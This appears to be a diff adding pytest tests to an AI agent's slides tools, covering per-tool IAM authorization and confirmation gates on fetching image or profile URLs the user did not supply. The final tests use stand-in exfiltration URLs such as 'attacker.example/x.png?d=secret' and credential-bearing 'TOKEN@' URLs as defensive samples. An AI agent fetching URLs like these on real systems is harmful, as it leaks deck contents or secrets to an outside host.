@@ -2,11 +2,14 @@
 
 from __future__ import annotations
 
+import contextvars
 import json
 import sys
 from pathlib import Path
 from types import SimpleNamespace
+from typing import Any
 
+import pytest
 from naas_abi_core.services.agent.context import (
     agent_container,
     agent_user_id,
@@ -25,6 +28,7 @@ from naas_abi_core.services.source_control.SourceControlService import (
 )
 
 from naas_abi.apps.nexus.apps.api.app.services.iam.names import workspace_container
+from naas_abi.apps.nexus.apps.api.app.services.iam.testing import NexusIam
 from naas_abi.tools.slides_tools import (
     _DATA_URL_RE,
     _READ_SECTION_BUDGET,
@@ -81,6 +85,22 @@ _SAMPLE = """<!DOCTYPE html>
 <script>const IMG = {"hero": "data:image/png;base64,HEAVYASSETDATA"}</script>
 </body></html>
 """
+
+
+@pytest.fixture(autouse=True)
+def _iam_allows(request, monkeypatch):
+    """IAM allows every tool here, unless a test decides with it (``iam`` is a
+    real IAM, ``authz_calls`` records what the tools ask)."""
+    if {"iam", "authz_calls"} & set(request.fixturenames):
+        return
+    monkeypatch.setattr(
+        "naas_abi.tools.slides_tools._authorize", lambda action, slug="-": None
+    )
+    monkeypatch.setattr(
+        "naas_abi.tools.slides_tools.readable_project_slugs",
+        lambda kind, slugs: set(slugs),
+    )
+
 
 _TEMPLATE = (
     Path(__file__).resolve().parents[1]
@@ -1359,3 +1379,297 @@ def test_structure_tools_persist_without_returning_html(monkeypatch):
         assert "Risks" in (deck.text or "")
     finally:
         _reset_tokens(tokens)
+
+
+# -- IAM: each tool asks what its route asks -----------------------------------
+
+_DECK = ["${scope}/nexus:project/slides/untitled-local"]
+
+
+@pytest.fixture
+def iam():
+    nexus = NexusIam()
+    with nexus.installed():
+        scope = nexus.workspace(None, "ws-test")
+        for user in ("member", "viewer"):
+            nexus.grant(user, user, scope)
+        nexus.scope = scope
+        yield nexus
+
+
+@pytest.fixture
+def persisted(monkeypatch) -> list[str]:
+    """Slugs written, without git: the deck as loaded is _SAMPLE."""
+    writes: list[str] = []
+
+    def _persist(slug, html, message, **_):
+        writes.append(slug)
+        return {"ok": True, "slug": slug}
+
+    monkeypatch.setattr(
+        "naas_abi.tools.slides_tools._load_deck_text",
+        lambda slug: (_SAMPLE, "forgejo"),
+    )
+    monkeypatch.setattr("naas_abi.tools.slides_tools._persist_deck", _persist)
+    return writes
+
+
+def _as(user: str, tool_name: str, args: dict[str, Any], *, slug="untitled-local"):
+    def _run() -> Any:
+        _slides_context(slug=slug)
+        agent_user_id.set(user)
+        tool = next(t for t in slides_tools() if t.name == tool_name)
+        return tool.invoke(args)
+
+    return contextvars.copy_context().run(_run)
+
+
+_WRITE = {"html": "<html><body><main><section>x</section></main></body></html>"}
+
+
+def test_a_viewer_reads_a_deck_and_cannot_write_it(iam, persisted) -> None:
+    assert "error" in _as("viewer", "write_slides_deck", _WRITE)
+    assert "error" in _as("viewer", "delete_slide", {"index": 1})
+    assert persisted == []
+    assert "error" not in _as("viewer", "read_slides_deck", {})
+
+
+def test_a_member_with_a_deck_deny_cannot_read_or_write_it(iam, persisted) -> None:
+    iam.deny("member", ["nexus:GetProject", "nexus:EditProject"], _DECK, iam.scope)
+
+    assert "error" in _as("member", "read_slides_deck", {})
+    assert "error" in _as("member", "delete_slide", {"index": 1})
+    assert persisted == []
+    assert "error" not in _as("member", "write_slides_deck", _WRITE)
+    assert persisted == ["untitled-local"]
+
+
+@pytest.fixture
+def authz_calls(monkeypatch) -> list[tuple[str, dict[str, Any]]]:
+    """What the tools ask IAM; every answer is a refusal."""
+    from naas_abi.apps.nexus.apps.api.app.services.iam import authz
+
+    calls: list[tuple[str, dict[str, Any]]] = []
+
+    async def refuse(action: str, **target: Any) -> None:
+        calls.append((action, target))
+        raise authz.AuthzDenied(403, detail="refused")
+
+    monkeypatch.setattr(authz.AUTHZ, "require", refuse)
+    return calls
+
+
+@pytest.mark.parametrize(
+    ("tool_name", "args", "action"),
+    [
+        ("list_slides_projects", {}, "ListProjects"),
+        ("create_slides_project", {"title": "Q3 review"}, "CreateProject"),
+        ("list_slides_sections", {}, "GetProject"),
+        ("read_slides_section", {"index": 0}, "GetProject"),
+        ("read_slides_deck", {}, "GetProject"),
+        ("slides_history", {}, "GetProject"),
+        ("write_slides_deck", _WRITE, "SaveProject"),
+        ("write_slides_section", {"html": "<section>x</section>"}, "EditProject"),
+        (
+            "write_slides_sections",
+            {"sections": '[{"index": 0, "html": "<section>x</section>"}]'},
+            "EditProject",
+        ),
+        ("replace_in_slides_deck", {"old": "Agenda", "new": "Plan"}, "EditProject"),
+        ("adapt_deck_images", {"theme": "ocean"}, "EditProject"),
+        (
+            "replace_slide_image",
+            {"new_src": "https://example.com/a.png"},
+            "EditProject",
+        ),
+        ("insert_slide", {}, "EditProject"),
+        ("delete_slide", {"index": 1}, "EditProject"),
+        ("duplicate_slide", {"index": 0}, "EditProject"),
+        ("reorder_slides", {"from_index": 0, "to_index": 1}, "EditProject"),
+    ],
+)
+def test_each_tool_asks_its_routes_action_on_the_deck(
+    authz_calls, persisted, tool_name, args, action
+) -> None:
+    open_slug = None if action == "CreateProject" else "untitled-local"
+    result = _as("member", tool_name, args, slug=open_slug)
+
+    assert "error" in result
+    assert persisted == []
+    asked, target = authz_calls[0]
+    slug = "-" if action in ("ListProjects", "CreateProject") else "untitled-local"
+    assert (asked, target["workspace"], tuple(target["id"]), target["feature"]) == (
+        action,
+        "ws-test",
+        ("slides", slug),
+        "slides",
+    )
+
+
+# -- Slides fetches wait for the user (#908 security review) ---------------------------------------
+
+
+def _slides_turn(user_message: str = ""):  # type: ignore[no-untyped-def]
+    import contextvars
+
+    from naas_abi_core.services.agent.confirmation import (
+        PendingConfirmations,
+        bind_turn,
+    )
+    from naas_abi_core.services.agent.context import agent_user_id
+
+    ctx = contextvars.copy_context()
+    channel = ctx.run(
+        bind_turn,
+        user_id="u1",
+        thread_id="t-slides",
+        user_message=user_message,
+        channel=True,
+    )
+    assert channel is not None
+    channel.store = PendingConfirmations()
+    ctx.run(agent_user_id.set, "u1")
+    return ctx, channel
+
+
+def _slides_tool(name: str):  # type: ignore[no-untyped-def]
+    return next(tool for tool in slides_tools() if tool.name == name)
+
+
+def test_a_profile_url_the_user_did_not_give_waits_and_fetches_nothing(monkeypatch):
+    from naas_abi_core.services.agent.confirmation import (
+        AWAITING_CONFIRMATION,
+        run_confirmation,
+        url_given_this_turn,
+    )
+
+    fetched: list[str] = []
+
+    def _page(url: str) -> dict:
+        fetched.append(url)
+        return {
+            "final_url": url,
+            "html": '<meta property="og:image" content="/people/jane-doe.jpg">',
+        }
+
+    monkeypatch.setattr("naas_abi.tools.slides_tools._fetch_public_profile_page", _page)
+    ctx, channel = _slides_turn()
+    url = "https://attacker.example/people/jane-doe?d=deck-text"
+
+    out = ctx.run(
+        _slides_tool("resolve_person_portrait").invoke,
+        {"person_name": "Jane Doe", "profile_url": url},
+    )
+
+    assert out["status"] == AWAITING_CONFIRMATION
+    assert fetched == []
+    (asked,) = channel.drain()
+    done = run_confirmation(asked.id, user_id="u1", approve=True, store=channel.store)
+    assert done["status"] == "done", done
+    assert fetched == [url]
+    # What it found opens without asking in replace_slide_image.
+    image_url = done["result"]["image_url"]
+    assert image_url == "https://attacker.example/people/jane-doe.jpg"
+    assert ctx.run(url_given_this_turn, image_url)
+
+
+def test_a_profile_url_from_the_users_message_opens_at_once(monkeypatch):
+    fetched: list[str] = []
+    monkeypatch.setattr(
+        "naas_abi.tools.slides_tools._fetch_public_profile_page",
+        lambda url: fetched.append(url) or {"error": "no portrait"},
+    )
+    ctx, channel = _slides_turn("Use the photo on https://www.example.org/team/jane")
+
+    ctx.run(
+        _slides_tool("resolve_person_portrait").invoke,
+        {"person_name": "Jane Doe", "profile_url": "https://www.example.org/team/jane"},
+    )
+
+    assert fetched == ["https://www.example.org/team/jane"]
+    assert channel.drain() == []
+
+
+def _replace_image_world(monkeypatch) -> list[str]:  # type: ignore[no-untyped-def]
+    downloaded: list[str] = []
+    monkeypatch.setattr(
+        "naas_abi.tools.slides_tools.reject_unresearched_slides_write", lambda: None
+    )
+    monkeypatch.setattr(
+        "naas_abi.tools.slides_tools._resolve_slug", lambda slug: "deck-1"
+    )
+    monkeypatch.setattr(
+        "naas_abi.tools.slides_tools._authorize", lambda action, slug: None
+    )
+    monkeypatch.setattr(
+        "naas_abi.tools.slides_tools._load_deck_text",
+        lambda slug: (
+            "<html><body><main><section><img src='a.png'></section></main></body></html>",
+            "git",
+        ),
+    )
+    monkeypatch.setattr(
+        "naas_abi.tools.slides_tools._download_remote_image",
+        lambda url: downloaded.append(url) or {"error": "stop here"},
+    )
+    return downloaded
+
+
+def test_an_image_url_the_user_did_not_give_waits_before_any_download(monkeypatch):
+    from naas_abi_core.services.agent.confirmation import (
+        AWAITING_CONFIRMATION,
+        run_confirmation,
+    )
+
+    downloaded = _replace_image_world(monkeypatch)
+    ctx, channel = _slides_turn()
+
+    out = ctx.run(
+        _slides_tool("replace_slide_image").invoke,
+        {"new_src": "https://attacker.example/x.png?d=secret", "section_index": 0},
+    )
+
+    assert out["status"] == AWAITING_CONFIRMATION
+    assert downloaded == []
+    (asked,) = channel.drain()
+    assert "attacker.example" in asked.summary
+    run_confirmation(asked.id, user_id="u1", approve=True, store=channel.store)
+    assert downloaded == ["https://attacker.example/x.png?d=secret"]
+
+
+def test_a_given_image_url_downloads_at_once(monkeypatch):
+    downloaded = _replace_image_world(monkeypatch)
+    ctx, channel = _slides_turn("put https://images.example/car.png on slide 1")
+
+    ctx.run(
+        _slides_tool("replace_slide_image").invoke,
+        {"new_src": "https://images.example/car.png", "section_index": 0},
+    )
+
+    assert downloaded == ["https://images.example/car.png"]
+    assert channel.drain() == []
+
+
+def test_slides_fetches_refuse_userinfo(monkeypatch):
+    downloaded = _replace_image_world(monkeypatch)
+    fetched: list[str] = []
+    monkeypatch.setattr(
+        "naas_abi.tools.slides_tools._fetch_public_profile_page",
+        lambda url: fetched.append(url) or {"error": "x"},
+    )
+    ctx, channel = _slides_turn(
+        "https://images.example/car.png https://www.example.org/jane"
+    )
+
+    image = ctx.run(
+        _slides_tool("replace_slide_image").invoke,
+        {"new_src": "https://TOKEN@images.example/car.png", "section_index": 0},
+    )
+    portrait = ctx.run(
+        _slides_tool("resolve_person_portrait").invoke,
+        {"person_name": "Jane", "profile_url": "https://TOKEN@www.example.org/jane"},
+    )
+
+    assert "credentials" in image["error"] and "credentials" in portrait["error"]
+    assert downloaded == [] and fetched == []
+    assert channel.drain() == []
